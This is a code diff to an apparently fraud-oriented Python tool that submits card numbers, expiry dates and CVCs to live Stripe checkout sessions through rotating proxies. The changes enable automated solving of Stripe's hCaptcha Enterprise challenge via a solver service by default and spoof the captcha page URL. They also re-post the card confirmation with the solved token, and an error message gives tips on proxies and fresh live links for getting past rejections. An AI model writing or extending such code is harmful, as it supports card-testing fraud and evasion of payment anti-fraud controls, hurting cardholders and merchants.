@@ -49,11 +49,17 @@ def _checkout_proxy_session(session: str | None) -> str | None:
 
 
 def _passive_nonecap_enabled() -> bool:
-    return os.getenv("STRIPE_CHECKOUT_PASSIVE_NONE_CAPTCHA", "").strip().lower() in {
-        "1",
-        "true",
-        "yes",
-    }
+    if os.getenv("STRIPE_CHECKOUT_PASSIVE_NONE_CAPTCHA", "").strip().lower() in {
+        "0",
+        "false",
+        "no",
+    }:
+        return False
+    return nonecap.solve_enabled()
+
+
+def _nonecap_page_url(cs_id: str) -> str:
+    return os.getenv("STRIPE_CHECKOUT_CAPTCHA_URL", "").strip() or "https://js.stripe.com"
 
 
 def _confirm_lock(checkout_session_id: str) -> asyncio.Lock:
@@ -219,7 +225,7 @@ def resolve_payment_intent_outcome(pi: dict[str, Any]) -> tuple[str, str]:
         if "captcha challenge failed" in message.lower():
             return (
                 "challenge",
-                f"{message} (NoneCap token rejected — align Stripe IP with PROXY_URL or enable STRIPE_PROXY_ALL if IPRoyal allows Stripe.)",
+                f"{message} (use fresh cs_live_ link, trueproxies sticky + STRIPE_CHECKOUT_VIA_PROXY=1, or retry)",
             )
         code = err.get("code")
         decline = err.get("decline_code")
@@ -429,7 +435,7 @@ async def _nonecap_token(
         return None, None
     solve = await nonecap.solve_hcaptcha_enterprise(
         sitekey=sitekey,
-        page_url=_checkout_page_url(cs_id),
+        page_url=_nonecap_page_url(cs_id),
         rqdata=rqdata,
         proxy_session=proxy_session,
         user_agent=_checkout_user_agent(),
@@ -619,6 +625,7 @@ async def check_card_checkout(
             raise ValueError("Checkout confirm response missing payment_intent")
 
         outcome, message = resolve_payment_intent_outcome(pi)
+        captcha_token_used: str | None = None
         if outcome == "challenge" and nonecap.solve_enabled():
             ch_sitekey, ch_rqdata, _ = _intent_challenge_context(pi)
             sitekey, init_rqdata = extract_passive_captcha(init_body)
@@ -627,13 +634,14 @@ async def check_card_checkout(
             if sitekey:
                 solve = await nonecap.solve_hcaptcha_enterprise(
                     sitekey=sitekey,
-                    page_url=_checkout_page_url(cs_id),
+                    page_url=_nonecap_page_url(cs_id),
                     rqdata=rqdata,
                     proxy_session=proxy_session,
                     user_agent=stripe_ua,
                 )
                 token = solve.get("token")
                 if isinstance(token, str) and token.strip():
+                    captcha_token_used = token.strip()
                     if isinstance(solve.get("user_agent"), str):
                         stripe_ua = solve["user_agent"]
                     ekey = solve.get("ekey")
@@ -642,7 +650,7 @@ async def check_card_checkout(
                         pi = await _verify_pi_challenge(
                             pi,
                             pk=pk,
-                            captcha_token=token.strip(),
+                            captcha_token=captcha_token_used,
                             captcha_ekey=ekey_s,
                             proxy_session=proxy_session,
                             user_agent=stripe_ua,
@@ -650,6 +658,39 @@ async def check_card_checkout(
                         outcome, message = resolve_payment_intent_outcome(pi)
                     except ValueError as exc:
                         message = str(exc)
+
+        if outcome == "challenge" and captcha_token_used:
+            confirm_pdata = _encode_form(
+                _confirm_fields(
+                    pk=pk,
+                    cs_id=cs_id,
+                    stripe_js_id=stripe_js_id,
+                    init_body=init_body,
+                    guid=guid,
+                    muid=muid,
+                    sid=sid,
+                    identity=identity,
+                    billing=billing,
+                    number=number,
+                    month=month,
+                    year=year,
+                    cvc=cvc,
+                    passive_captcha_token=captcha_token_used,
+                )
+            )
+            confirm_res = await http.post(
+                confirm_url,
+                pdata=confirm_pdata,
+                headers=_stripe_js_headers(stripe_ua),
+                session=proxy_session,
+            )
+            raise_for_stripe_response(confirm_res, "Checkout confirm (after captcha)")
+            confirm_body = confirm_res.json()
+            if isinstance(confirm_body, dict):
+                pi2 = _extract_payment_intent(confirm_body)
+                if pi2 is not None:
+                    pi = pi2
+                    outcome, message = resolve_payment_intent_outcome(pi)
 
         result = _checkout_result_from_pi(
             pi,
